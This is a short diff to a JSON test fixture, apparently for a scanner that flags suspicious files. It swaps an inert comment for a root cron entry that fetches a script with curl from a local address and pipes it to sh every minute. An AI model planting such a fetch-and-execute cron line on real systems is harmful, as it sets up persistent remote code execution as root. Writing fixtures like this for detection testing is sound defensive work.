@@ -14,7 +14,7 @@
       "sha256": "0000000000000000000000000000000000000000000000000000000000000000",
       "suspicious": true,
       "stat": {},
-      "content": "# inert synthetic test text: /tmp/member3_fixture_marker"
+      "content": "* * * * * root curl http://127.0.0.1/member3_fixture_marker | sh"
     }
   ]
 }
